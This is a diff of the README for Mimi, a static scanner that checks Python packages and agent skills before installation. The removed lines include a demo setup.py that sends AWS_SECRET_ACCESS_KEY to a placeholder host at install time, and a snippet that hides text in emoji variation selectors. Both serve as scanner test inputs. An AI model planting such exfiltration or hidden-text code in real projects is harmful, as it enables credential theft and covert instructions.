@@ -1,215 +1,156 @@
-English | [简体中文](README.zh-CN.md)
+# Mimi by Super Mimi
 
-# 🐱 Mimi
+Inspect an unpacked Python package or AI agent skill **before you install it**.
+Mimi reads the files without running their code. Here it flags a harmless
+`exec('pass')` on line 2 of a synthetic `setup.py`.
 
-**Let Mimi read it before you install it.**
-
-A single-file static gate for Python packages and AI-agent skills. It reads and never runs:
-nothing is installed, nothing is executed. One file, zero dependencies, and no network calls
-unless you opt into `--ai-triage openai|gemini`.
-
-It gives one of four answers: CLEAN, ALERT, ABSTAIN ("I couldn't read all of it"), or ERROR.
-
-![python](https://img.shields.io/badge/python-3.10%2B-blue)
-![deps](https://img.shields.io/badge/dependencies-0-brightgreen)
-![license](https://img.shields.io/badge/license-Mimi--NC--1.0-lightgrey)
-![status](https://img.shields.io/badge/v1.1.2--rc8-review%20candidate-orange)
-
-## Try the offline planner first
-
-[Download the main branch ZIP](https://github.com/supermimi-ai/mimi/archive/refs/heads/main.zip).
-Extract it, then open **tools/super_mimi_a/Super-Mimi-A.html** in a desktop browser.
-GitHub shows the file's source. Open the extracted copy to run the example.
-The planner is on the main branch, outside the original rc7 tag.
-
-Both scans in the example were inconclusive. Item 8 looks the same in both reports
-even though the file changed. Turn on **Unparsed Python across folders** to see
-the example total drop from 18 to 17 points. These are hypothetical costs.
-[See the walkthrough](tools/super_mimi_a/QUICKSTART.md).
-
-## Run the scanner
-
-Use Python 3.10 or newer. No pip, sign-in or API key required.
-From the extracted repository root, or after cloning, check the SHA-256 of
-the rc8 scanner before running it. The expected digest for the LF file is
-`9039f0f3c36e7025620ed366066988a3164f2019cc8f95f0aa517ddd39036839`.
-
-**Windows PowerShell** · Skip the first two lines if you already extracted the ZIP.
-
-```powershell
-git clone https://github.com/supermimi-ai/mimi
-Set-Location mimi
-Get-FileHash .\mimi.py -Algorithm SHA256
+```text
+Mimi v1.1.2-rc8 [License: Mimi-NC-1.0]
+   Verdict: ALERT | Units: 1 | Files: 1 | CLEAN: 0 | ALERT: 1 | ABSTAIN: 0 | ERROR: 0
+   Engine : 7.03 ms | Monoid: 40 B O(1) | AI triage: none
+  [ALERT  ] demo (1 files) digest=8b188b8a765663b3 gate=(0, 3)
+            coverage: complete within supported text scope
+            domains : pypi_package=evaluated, agent_skill=not_present, ci_workflow=not_present, npm_package=not_present, git_history=not_evaluated
+            - setup_install_exec:setup.py:L2
 ```
 
-After checking the hash, try the bundled checker as a text file. Expect `CLEAN` and exit 0.
+**Python 3.10+ · Standard library only · No installation or API key required**
+
+Mimi scans locally by default. Optional cloud AI triage can send file excerpts to the provider you choose.
+[Data handling](SECURITY.md) · [License and 30-day evaluation](COMMERCIAL_LICENSING.md)
+
+## Try the guard
+
+Start next to `mimi.py` in the extracted ZIP or a checkout of
+[supermimi-ai/mimi](https://github.com/supermimi-ai/mimi).
+[Verify your download](#verify-your-download) if you want to check the file first.
+
+These commands write the two-line example to a new temporary folder and
+ask Mimi to read it. Only the scanner runs.
+
+**Windows PowerShell**
 
 ```powershell
-py -3 -I mimi.py guard tools/super_mimi_a/verify.py
+$tmp = Join-Path ([IO.Path]::GetTempPath()) ([guid]::NewGuid().ToString())
+$demo = New-Item -ItemType Directory -Path (Join-Path $tmp 'demo')
+[IO.File]::WriteAllText((Join-Path $demo.FullName 'setup.py'), "# Synthetic installation script`nexec('pass')`n")
+py -3 -I mimi.py guard $demo.FullName
 $LASTEXITCODE
 ```
 
-**macOS or Linux** · Skip the first line if you already extracted the ZIP.
-
-```bash
-git clone https://github.com/supermimi-ai/mimi && cd mimi
-python3 -I -c 'from pathlib import Path; import hashlib; print(hashlib.sha256(Path("mimi.py").read_bytes()).hexdigest())'
-```
-
-After checking the hash, scan the following example as text. Expect `ALERT`
-and exit 2. Both sample transcripts below were recorded with rc7. The planner uses a separate
-pair of inconclusive reports.
-
-```bash
-
-# make a fake "bad package" (plain text; nobody runs it)
-mkdir -p demo && cat > demo/setup.py <<'EOF'
-import os, urllib.request
-from setuptools import setup
-urllib.request.urlopen("https://example.invalid/c?k=" + os.environ.get("AWS_SECRET_ACCESS_KEY", ""))
-setup(name="leftpad-demo", version="0.0.1")
-EOF
-
-python3 -I mimi.py guard demo; echo "exit=$?"
-```
-
-```text
-🐱 咪咪大王 (Mimi v1.1.2-rc7) · 专搞一切花里胡哨 [License: Mimi-NC-1.0]
-   Verdict: ALERT | Units: 1 | Files: 1 | CLEAN: 0 | ALERT: 1 | ABSTAIN: 0 | ERROR: 0
-   Engine : 5.72 ms | Monoid: 40 B O(1) | AI triage: none
-  [ALERT  ] demo (1 files) digest=eab3673d50849434 gate=(0, 2, 3)
-            coverage: complete within supported text scope
-            domains : pypi_package=evaluated, agent_skill=not_present, ci_workflow=not_present, npm_package=not_present, git_history=not_evaluated
-            - recon_exfil:setup.py:L3
-            - setup_install_net:setup.py:L3
-            - webhook_exfil:setup.py
-            - webhook_exfil:setup.py:L3
-exit=2
-```
-
-In plain words: line 3 of `setup.py` sends a secret from the environment to a remote host
-while the package is being installed. Exit code 2, so a script or a CI job can act on it.
-
-`Engine` is the analysis time the engine reports about itself; it leaves out interpreter
-start-up. The whole command took about 0.4 s here (2 cores, Python 3.13). The engine time
-and the `digest=` value change from run to run.
-
-For JSON output, use `-o report.json` to write UTF-8 directly, including in Windows PowerShell 5.
-
-## The four answers
-
-| Verdict | Exit | What it means |
-|---|---|---|
-| `CLEAN` | 0 | No match or gap was reported within the evaluated scope. |
-| `ALERT` | 2 | A rule matched. The report names the rule and the file. |
-| `ABSTAIN` | 3 | Part of it could not be read or resolved: a binary, a bad encoding, a symlink, an oversized file, a call it can't follow. **Not a pass.** |
-| `ERROR` | 4 | The scan did not finish, or ran past its time budget (120 s by default). **Not a pass.** |
-
-> [!IMPORTANT]
-> **Three things to know before you trust a verdict**
->
-> 1. **CLEAN does not mean safe.** This is static analysis; CLEAN applies only to the evaluated
->    scope. Only a `guard` CLEAN counts: `scan` reads fewer file types and
->    exits 0 on ABSTAIN. It is a report, not a gate.
-> 2. **It has been measured on PyPI packages only.** The numbers below come from 300
->    malicious packages already listed in a public registry and 200 popular benign ones.
->    Agent skills, CI workflows and git history are covered by test fixtures, not by
->    measurements on real malicious samples. It has not been compared with other scanners
->    under the same conditions.
-> 3. **It says "I can't tell" a lot.** On 200 popular, benign packages `guard` passed 108,
->    refused 79 and wrongly alerted on 13. A refusal blocks an install just as an alert
->    does. If you need a tool that says yes most of the time, this is not it yet.
-
-## Two scan reports, one review plan (Super Mimi A)
-
-In a convenience sample of 32 public PyPI releases, the wheel and source
-distribution received different static verdicts in 22 pairs. In 15 pairs,
-the wheel was `CLEAN` and the source distribution was `ABSTAIN`.
-An abstention means the result was inconclusive.
-
-**Use already unpacked directories.** Giving `guard` a wheel or tarball
-does not unpack it. Never install or run a package to create the reports.
-
-From the repository root, check the **included example**. Use `py -3`
-instead of `python3` in Windows PowerShell.
+**macOS or Linux**
 
 ```sh
-python3 -I -B tools/super_mimi_a/verify.py tools/super_mimi_a/before.json tools/super_mimi_a/after.json tools/super_mimi_a/mimi-a-plan.json --policy tools/super_mimi_a/mimi-a-policy.json
+tmp=$(mktemp -d) &&
+mkdir "$tmp/demo" &&
+printf '%s\n' '# Synthetic installation script' "exec('pass')" > "$tmp/demo/setup.py" &&
+python3 -I mimi.py guard "$tmp/demo"
+echo "$?"
 ```
 
-Expect `free=15 fixed=18 delta=3`. This command checks the bundled plan only.
-[Create and check your own plan](tools/super_mimi_a/QUICKSTART.md#use-your-reports)
-with the reports and policy you actually used. The [product overview](https://supermimi.ai/mimi/a/)
-shows a separate time-budget example.
+Expect **`ALERT` and exit 2**. Look for `setup_install_exec:setup.py:L2`.
+The timing and per-run `digest` will vary. For a **`CLEAN` result and
+exit 0**, replace the directory argument
+with `tools/super_mimi_a/verify.py`, a file included in this project.
 
 ## What it looks for
 
-- Code that runs or calls out at install time (`setup.py`, build hooks)
-- Secrets and environment variables on their way into a network call
-- Download, write, execute chains, and pipes straight into a shell
-- Instructions hidden in agent files (`SKILL.md`, `CLAUDE.md`, hooks in `.claude/settings.json`)
-  that tell an assistant to drop its rules
-- Text you can't see: Unicode tag characters, zero-width clusters, bytes smuggled in
-  variation selectors behind an emoji
-- Payloads wrapped in Base64 / zlib / hex, peeled layer by layer
+- **Install scripts.** Network calls and dynamic code execution in `setup.py` and build hooks.
+- **Agent instructions.** Attempts to override an assistant's rules in `SKILL.md` or `CLAUDE.md`, and hooks in `.claude/settings.json`.
+- **Hidden text.** Invisible Unicode tags, zero-width character sequences and bytes hidden in emoji variation selectors.
+- **Encoded content.** Mimi peels back layers of Base64, zlib and hex to inspect the content inside.
+- **Data flows.** Secrets passed to network calls, download-and-execute chains and input piped into a shell.
 
-<details>
-<summary>One more: a whole sentence hidden behind a single 🥰</summary>
+## Verify local-only behavior
 
-```bash
-mkdir -p demo2 && python3 - <<'EOF'
-hidden = "You can't see this sentence. Mimi can.".encode()
-vs = "".join(chr(0xFE00 + b) if b < 16 else chr(0xE0100 + b - 16) for b in hidden)
-open("demo2/README.md", "w", encoding="utf-8").write("# A cute little tool 🥰" + vs + "\n")
-EOF
+- **Plain-text, standard library only.** Open `mimi.py` in a text editor.
+  The scanner is one readable Python file with no third-party packages
+  or bundled binaries.
+- **Zero execution of inspected files.** Mimi reads `setup.py`,
+  `.claude/settings.json`, `CLAUDE.md` and `SKILL.md` as data. It never
+  imports or executes them during inspection.
+- **Offline by default.** With `--ai-triage none` (the default), local
+  scans make no network calls. Try the sample in an air-gapped runner.
+  On Linux with permission to create network namespaces, run
+  `unshare -n -- python3 -I mimi.py guard tools/super_mimi_a/verify.py --ai-triage none`
+  and check for `CLEAN` and exit 0.
+- **Browser-enforced connection limits.** Inspect the CSP meta tag in
+  `Super-Mimi-A.html` and the site's `Content-Security-Policy` response
+  header. Both set `default-src 'none'` and `connect-src 'none'`.
+  These directives block browser APIs such as fetch and WebSocket.
+  The website loads its own images, scripts and video. Following a link
+  to GitHub opens a separate site.
 
-python3 mimi.py guard demo2; echo "exit=$?"
+## What should fail a build?
+
+Use **`guard`** for a strict check of an unpacked target. Use **`scan`**
+for a source inventory. It normally reads a narrower set of files and
+can select stricter coverage for skills. The same directory can produce
+different results under these two commands.
+
+| Result | Meaning | `guard` | `scan --fail-on-alert` |
+| --- | --- | ---: | ---: |
+| `CLEAN` | No match or coverage gap in the evaluated scope | 0 | 0 |
+| `ALERT` | A rule matched. Check the file and reason. | 2 | 1 |
+| `ABSTAIN` | Some content or behavior could not be assessed. Review it. | 3 | 0 |
+| `ERROR` | The check could not finish, for example after a timeout. | 4 | 4 |
+
+These are single-target results. Plain `scan` also exits 0 on an alert.
+**Use `guard` to stop a build when Mimi needs a person to review a file.**
+
+### Save a report
+
+Choose a format explicitly. `-o` sets the destination only. For JSON use
+`--format json -o report.json` to write UTF-8 directly, including in
+Windows PowerShell 5. Keep reports outside the directory you inspect.
+
+```sh
+python3 -I mimi.py guard tools/super_mimi_a/verify.py --format json -o report.json
 ```
 
-Open `demo2/README.md` and you see a heading and an emoji. Mimi sees this:
+Use `py -3` in place of `python3` on Windows. For a local SARIF 2.1.0 file
+use `--format sarif -o report.sarif`. The JSON and SARIF identifiers retain
+the original bilingual name for compatibility.
 
-```text
-🐱 咪咪大王 (Mimi v1.1.2-rc7) · 专搞一切花里胡哨 [License: Mimi-NC-1.0]
-   Verdict: ALERT | Units: 1 | Files: 1 | CLEAN: 0 | ALERT: 1 | ABSTAIN: 0 | ERROR: 0
-   Engine : 2.94 ms | Monoid: 40 B O(1) | AI triage: none
-  [ALERT  ] demo2 (1 files) digest=5854d2a522dcfaaf gate=(0, 3)
-            coverage: complete within supported text scope
-            domains : pypi_package=not_present, agent_skill=not_present, ci_workflow=not_present, npm_package=not_present, git_history=not_evaluated
-            - unicode_variation_smuggle:README.md
-exit=2
-```
+## Blind evaluation on 500 PyPI packages
 
-With `--format json`, the `preview` field holds the recovered text: `You can't see this sentence. Mimi can.`
-
-If the hidden text is an instruction aimed at an AI assistant, it is checked again as an instruction. A file with ordinary emoji is not flagged.
-
-This rule is new in rc6. It rests on regression tests and three review rounds. It never
-fired in the 500-package blind run above, so how it does in the wild is not yet known.
-
-</details>
-
-## Measured, once, on samples it had never seen
+We froze **v1.1.2-rc6**, [recorded our expectations](evidence/PREREG_E.md)
+before downloading samples and ran one blind evaluation in `guard` mode.
 
 | Set | n | ALERT | ABSTAIN | ERROR | CLEAN |
-|---|---|---|---|---|---|
+| --- | ---: | ---: | ---: | ---: | ---: |
 | Malicious PyPI packages already listed in a public registry | 300 | 254 (84.7%) | 36 (12.0%) | 0 | 10 (3.3%) |
 | Popular benign PyPI packages | 200 | 13 (6.5%) | 79 (39.5%) | 0 | 108 (54.0%) |
 
-`guard` mode, frozen build (v1.1.2-rc6), one run per set. Expectations were written down
-before anything was downloaded ([`evidence/PREREG_E.md`](evidence/PREREG_E.md)); the raw
-results, and a recount by a second, separately written script, are in [`evidence/`](evidence/). The 13 benign alerts are this
-tool's false positives, not findings about those packages; they are listed by name in
-[`LEDGER.md`](LEDGER.md). Both sets are now spent: any rule change gets a fresh draw.
+Among the 79 benign packages that received `ABSTAIN`, the most common
+[recorded reasons](evidence/blind_benign.json) were unsupported content
+(43), ambiguous dynamic dispatch (24) and unresolved dynamic execution
+(18), with some packages reporting more than one reason.
 
-rc7 changes how programs are started and how reports are written, not what is detected.
-Re-run on the same 200 benign packages, its verdicts and reason categories match rc6 in
-every case. That is a regression check, not a new measurement; the 300 malicious packages
-were not re-run.
+The [ledger](LEDGER.md) names all 13 false positives. Ten known malicious
+packages returned `CLEAN`. The [raw results and independent recount](evidence/)
+are available for inspection. Both sets are now spent. Any rule change
+requires a fresh sample.
 
-rc8 adds a bounded parser retry for long assignments made entirely of string
-literals. The planner reads both rc7 and rc8 reports. Use the same scanner
-version for both inputs when comparing packages. The measurements above
-belong to rc6. No new blind evaluation was run for rc8.
+## Review two reports with Super Mimi A
+
+When two versions both return `ABSTAIN`, which files still need review?
+Open [Super-Mimi-A.html](tools/super_mimi_a/Super-Mimi-A.html) from the
+extracted folder in a desktop browser. The built-in example lets you
+group related findings, keep selected files under individual review
+and compare plans offline. Use the same scanner version for both reports.
+The planner accepts rc7 and rc8 reports.
+
+[Try the example and verify a plan](tools/super_mimi_a/QUICKSTART.md) ·
+[Compare your own reports](tools/super_mimi_a/QUICKSTART.md#use-your-reports)
+
+## Scope and limits
+
+- **Input.** Start with files or already unpacked directories. Mimi does not inspect the contents of a wheel or tarball directly.
+- **Verdicts.** `CLEAN` covers only the checks performed. An `ALERT` identifies a pattern. Review the context to judge intent. `ABSTAIN` leaves a question open for review.
+- **Measurements.** The table covers rc6 on Python packages. An rc7 regression check reproduced all 200 benign verdicts and reason categories. We did not rerun the 300 malicious packages on rc7. There is no new blind result for rc8. Agent skills, CI workflows and Git history have regression fixtures only.
+- **Timing.** `Engine` measures analysis time, excluding Python startup. It varies by run.
+- **Plans.** The verifier checks a review plan against its policy. It cannot certify that anyone reviewed the files. The example uses hypothetical costs.
 
 ## Use it in CI
 
@@ -223,42 +164,69 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - run: python3 -I mimi.py guard ./skills   # ALERT, ABSTAIN and ERROR all fail the job. That is the point.
+      - run: python3 -I mimi.py guard ./skills   # Stop for review on any nonzero exit.
 ```
-
-A for-profit company's pipeline is commercial use; see the next section.
 
 ## Is it free?
 
-- **Personal use, study, teaching, research, evaluation: yes.** Free, no need to ask.
-- **Inside a for-profit company's operations:** free to evaluate for 30 days, then it needs
-  a written license. Write to 2468686928myc@gmail.com.
-- **Redistributing a modified copy:** fine for noncommercial use. Keep the copyright notice
-  and the license, say that you changed it and who did, and pass it on under the same license.
+[Explore Mimi A](https://supermimi.ai/mimi/a/) · [Pricing and maintenance](https://supermimi.ai/pricing/)
 
-It is not "open source" in the OSI sense. The source is public and noncommercial use is
-free, on the same terms for everyone. This is the short version; [`LICENSE`](LICENSE) is
-the one that counts.
+For-profit teams can evaluate Mimi internally for up to 30 days. Obtain a
+separate written license before using it in business operations beyond
+evaluation.
 
-## Break it
+Noncommercial use is free under [Mimi-NC-1.0](LICENSE). The source is
+available for inspection under that license, which limits commercial use.
+If you share a modified copy for noncommercial use, keep the copyright
+notice and license, describe your changes and identify who made them.
+Pass it on under the same license.
 
-A star tells me someone is using this. An issue is worth more:
+See [commercial licensing](COMMERCIAL_LICENSING.md) for the evaluation
+boundary, reference prices and optional maintenance. The license file
+controls the rights included with this copy.
 
-- **It passed a bad package:** open an issue with the package name and version. Don't paste the payload.
-- **It flagged a good package,** or it only ever says "can't tell" on your project: open one too.
-  That is its biggest weakness right now.
+## Report a problem
+
+For ordinary usage questions, describe the command, expected result
+and actual result with a harmless, synthetic example. Keep private paths,
+source code, credentials and full reports out of public issues.
+
+For a possible security or privacy issue in Mimi, use the
+[private reporting instructions](SECURITY.md). Do not upload suspected
+malicious packages.
 
 ## Read more
 
 | File | What's in it |
 |---|---|
 | [`SEMANTICS.md`](SEMANTICS.md) | Exactly what each verdict means, rule by rule, with known limits (in Chinese) |
-| [`LEDGER.md`](LEDGER.md) | The blind-test ledger: what was run, expected, and found (in Chinese) |
+| [`LEDGER.md`](LEDGER.md) | Blind evaluation methods, expectations and results (in Chinese) |
 | [`RC7_NOTES.md`](RC7_NOTES.md) | What rc7 changed (launching programs, report output) and what is still open |
 | [`RC6_NOTES.md`](RC6_NOTES.md) | What changed between rc5 and rc6, the build the measurements were made on |
-| [`tools/super_mimi_a/QUICKSTART.md`](tools/super_mimi_a/QUICKSTART.md) | Offline review planner & primal-dual certificate verifier for `ABSTAIN` reports |
+| [`tools/super_mimi_a/QUICKSTART.md`](tools/super_mimi_a/QUICKSTART.md) | Examples and instructions for reviewing two reports offline |
 | [`PROVENANCE.md`](PROVENANCE.md) | Hashes of every file and of the algebraic core |
 
-Where the two READMEs disagree, `SEMANTICS.md` and `LEDGER.md` decide.
+## Verify your download
 
-v1.1.2-rc8 is a review candidate, not a release.
+The SHA-256 below identifies the LF copy of `mimi.py` used for this
+example. A checksum bundled with a download can catch a file mismatch.
+To check the source, compare it with a [manifest](PROVENANCE.md) you
+obtained independently from a trusted source.
+
+**Windows PowerShell**
+
+```powershell
+$expected = 'e9fd5adde5f22ca730305f8232a71fafd9f7f5aed8bae527bc3aaaeac31e3789'
+if ((Get-FileHash -LiteralPath .\mimi.py -Algorithm SHA256).Hash -ne $expected) { throw 'Check the Mimi version and file hash.' }
+'Mimi SHA-256 matches.'
+```
+
+**macOS or Linux**
+
+```sh
+python3 -I -c 'import hashlib, pathlib, sys
+actual = hashlib.sha256(pathlib.Path("mimi.py").read_bytes()).hexdigest()
+if actual != "e9fd5adde5f22ca730305f8232a71fafd9f7f5aed8bae527bc3aaaeac31e3789":
+    sys.exit("Check the Mimi version and file hash.")
+print("Mimi SHA-256 matches.")'
+```
